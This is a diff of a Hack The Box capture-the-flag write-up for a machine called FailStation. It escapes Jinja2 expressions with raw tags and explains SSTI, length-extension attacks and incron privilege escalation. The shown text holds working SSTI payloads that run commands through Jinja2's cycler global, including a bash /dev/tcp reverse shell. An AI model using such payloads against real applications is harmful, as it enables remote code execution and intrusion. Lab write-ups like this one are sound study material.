@@ -55,7 +55,7 @@ FailStation is an HTB machine with a medium Linux skill level, focusing on websi
 ## 2. Concepts You Need to Understand
 
 - **Insecure deserialization:** When an application reads a file or network message and turns it back into live objects or executable logic without checking that the content is safe first. Here, the server does not just parse the uploaded save file — it executes a chunk of it as code. That is the difference between a parser and an interpreter: one reads data, the other obeys it.
-- **Server-Side Template Injection (SSTI):** Happens when user-controlled text ends up inside a template engine's rendering step instead of being treated as plain data. Jinja2 (Python's templating library) will happily evaluate `{{ 7*7 }}` as an expression if it is handed the text as a template rather than as a value — so if an attacker can control that text, they can control what the server executes.
+- **Server-Side Template Injection (SSTI):** Happens when user-controlled text ends up inside a template engine's rendering step instead of being treated as plain data. Jinja2 (Python's templating library) will happily evaluate `{% raw %}{{ 7*7 }}{% endraw %}` as an expression if it is handed the text as a template rather than as a value — so if an attacker can control that text, they can control what the server executes.
 - **Secret-prefix hashing vs. HMAC:** A tempting but broken way to "sign" data is `hash(secret + message)`. Hash functions like SHA-256/SHA-512 process data in fixed-size blocks and expose their entire internal state as the output digest. If you know one valid `(message, hash)` pair, you can resume the hashing computation from that exposed state and keep going — appending your own data and producing a valid hash for `secret + message + padding + your_data`, without ever learning the secret. This is called a **length-extension attack**, and it is exactly why real signing schemes use HMAC (`hmac.new(key, message)`), which is built specifically to resist it.
 - **incron:** A filesystem-event version of cron — instead of running on a schedule, it watches a directory and runs a command whenever a file shows up (is created, modified, etc). If that command runs as root and the directory is writable by a lower-privileged account, then "I can write a file here" quietly becomes "I can run code as root."
 
@@ -368,7 +368,7 @@ cur = conn.cursor()
 cur.execute("SELECT user_id, game_id FROM leaderboard WHERE game_id=1 ORDER BY rank_score DESC LIMIT 1")
 uid, gid = cur.fetchone()
 cur.execute("UPDATE leaderboard SET display_name=%s, score='999999', rank_score=999999 "
-            "WHERE user_id=%s AND game_id=%s", ("{{7*7}}", uid, gid))
+            "WHERE user_id=%s AND game_id=%s", ("{% raw %}{{7*7}}{% endraw %}", uid, gid))
 conn.commit()
 ```
 Pushing the change through the top row's `rank_score` guarantees it will appear first in the rendered list, making the result easy to spot.
@@ -380,8 +380,8 @@ www-data@failstation:~$ curl -s http://127.0.0.1:9000/api/v1/top
 
 > Escalate the probe to command execution
 ```python
-payload = "{{cycler.__init__.__globals__.os.popen('id').read()}}"
-# ... same update query, with payload in place of "{{7*7}}"
+payload = "{% raw %}{{cycler.__init__.__globals__.os.popen('id').read()}}{% endraw %}"
+# ... same update query, with payload in place of "{% raw %}{{7*7}}{% endraw %}"
 ```
 
 > Get a reverse shell
@@ -391,9 +391,9 @@ $ rlwrap nc -lvnp 4445
 ```
 ```python
 payload = (
-    "{{cycler.__init__.__globals__.os.popen("
+    "{% raw %}{{cycler.__init__.__globals__.os.popen({% endraw %}"
     f"'bash -c \"bash -i >& /dev/tcp/{IP}/{PORT} 0>&1 &\"'"
-    ").read()}}"
+    "{% raw %}).read()}}{% endraw %}"
 )
 assert len(payload) <= 190   # must fit the display_name column
 # ... same update query, then: curl -s http://127.0.0.1:9000/api/v1/top >/dev/null  (to trigger it)
@@ -401,7 +401,7 @@ assert len(payload) <= 190   # must fit the display_name column
 
 **<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:**
 ```text
-1 '{{7*7}}' → '#1 49 — 999999 pts'
+1 '{% raw %}{{7*7}}{% endraw %}' → '#1 49 — 999999 pts'
 ```
 The expression evaluated to `49` instead of being shown as literal text — confirmed server-side template injection, powered by Jinja2's `cycler` builtin.
 
